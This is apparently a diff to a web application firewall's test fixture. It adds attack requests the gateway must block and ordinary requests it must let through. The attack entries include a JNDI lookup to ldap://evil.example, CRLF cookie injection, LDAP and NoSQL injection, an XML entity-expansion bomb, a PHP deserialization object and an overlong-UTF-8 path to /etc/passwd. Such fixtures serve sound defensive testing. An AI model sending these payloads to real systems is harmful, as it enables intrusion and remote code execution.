@@ -46,7 +46,20 @@ export const ATTACKS = {
   'MAX-001': { path: "/search?q=it's", body: '', mode: 'maximum' },
   'MAX-002': { path: '/search?q=<b>hi</b>', body: '', mode: 'maximum' },
   'MAX-003': { path: '/search?q=%3Cscript%3E', body: '', mode: 'maximum' },
-  'MAX-004': { path: '/', body: '', headers: { 'user-agent': 'sqlmap/1.7' }, mode: 'maximum' },
+  // Normal mode on purpose: at score 60 this rule sat under the normal threshold of 70 and could
+  // never block. The test now proves it blocks where it matters, not only in Max Protection.
+  'MAX-004': { path: '/', body: '', headers: { 'user-agent': 'sqlmap/1.7' } },
+  // Added 2026-12-19 with the coverage pass the attack simulator forced: each of these payloads
+  // used to go straight through the gateway.
+  'REDIR-001': { path: '/redirect?url=https://evil.example/login', body: '' },
+  'CRLF-001': { path: '/search?q=x%0d%0aSet-Cookie:session=attacker', body: '' },
+  'LDAP-001': { path: '/login?u=*)(uid=*))(|(uid=*', body: '' },
+  'XXE-002': { path: '/api/xml', body: '<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol1 "&lol;&lol;&lol;">]><lolz>&lol1;</lolz>' },
+  'SSTI-002': { path: '/greet?name=${7*7}', body: '' },
+  'JNDI-002': { path: '/login?u=${${lower:j}ndi:ldap://evil.example/a}', body: '' },
+  'NOSQL-002': { path: '/api/login', body: 'username[$ne]=x&password[$ne]=x' },
+  'DESER-002': { path: '/api/import', body: 'O:8:"stdClass":1:{s:4:"exec";s:2:"id";}' },
+  'ENC-001': { path: '/file?name=%c0%ae%c0%ae%c0%afetc%c0%afpasswd', body: '' },
 };
 
 // Ordinary traffic. None of it may fire a rule in normal mode; a WAF that blocks real users
@@ -64,6 +77,36 @@ export const BENIGN = [
   { path: '/api/login', body: '{"username":"hima","password":"correct horse"}' },
   { path: '/?q=drop+the+idea', body: '' },
   { path: '/?q=3+%3E+2', body: '' },
+  // The cases the 2026-12-19 rules could plausibly break. Every one of these is a request a real
+  // person makes, and every one must stay clean.
+  { path: '/?next=/dashboard', body: '' },
+  { path: '/?return_to=%2Fsettings%2Fprofile', body: '' },
+  { path: '/?url=/local/page', body: '' },
+  { path: '/?q=the+location+of+the+file', body: '' },
+  { path: '/?q=url+is+https%3A%2F%2Fexample.com', body: '' },
+  { path: '/oauth/callback?redirect_uri=https%3A%2F%2Fapp.example.com%2Fcb&code=abc', body: '', headers: { host: 'app.example.com' } },
+  { path: '/?q=line+one%0Aline+two', body: '' },
+  { path: '/api/notes', body: '{"note":"line one\\nline two"}' },
+  { path: '/api/notes', body: '{"note":"first paragraph\\n\\nsecond paragraph"}' },
+  { path: '/?q=item%5Bid%5D', body: '' },
+  { path: '/?q=1%26%26b%3D2', body: '' },
+  { path: '/?id=5&&cat=3', body: '' },
+  { path: '/?q=O%3A8+is+a+serialized+prefix', body: '' },
+  { path: '/?filter=(a=1)', body: '' },
+  { path: '/?q=%24%7Bprice%7D+and+%24%7Btotal%7D', body: '' },
+  { path: '/?q=1+%2B+2+%3D+3', body: '' },
+  { path: '/api/search', body: '{"q":"{{product.name}}","page":2}' },
+  { path: '/api/orders', body: '{"id":4821,"total":"$49.90","status":"open"}' },
+  { path: '/?q=%D8%A3%D9%87%D9%84%D8%A7+%D8%A8%D9%83', body: '' },
+  { path: '/?q=c%2B%2B+tutorial', body: '' },
+  { path: '/?q=select+*+from+my+heart', body: '' },
+  { path: '/api/login', body: 'username=hima&password=correct+horse' },
+  { path: '/?q=a%3Db%26c%3Dd', body: '' },
+  { path: '/?q=100%25+done', body: '' },
+  { path: '/?q=%3C3+you', body: '' },
+  { path: '/api/xml', body: '<?xml version="1.0"?><order><item qty="2">widget</item></order>' },
+  { path: '/?q=range+2024-2025', body: '' },
+  { path: '/?q={{not+a+template}}', body: '' },
 ];
 
 function runRuleChecks() {
